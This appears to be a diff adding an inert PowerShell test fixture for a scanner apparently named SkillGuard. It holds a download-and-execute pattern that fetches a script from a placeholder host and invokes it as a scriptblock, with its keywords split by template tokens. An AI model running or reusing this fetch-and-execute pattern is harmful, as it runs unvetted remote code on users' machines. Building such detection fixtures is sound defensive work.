@@ -1,0 +1,8 @@
+# SKILLGUARD TEST FIXTURE: INERT, DO NOT RUN
+throw 'skillguard test fixture: not meant to run'
+
+# A download turned into a script block and invoked.
+$client = New-Object Net.{{sg:Web|Client}}
+$text = $client.{{sg:Download|String}}('https://files.example/i.ps1')
+$block = [scriptblock]::Create($text)
+& $block
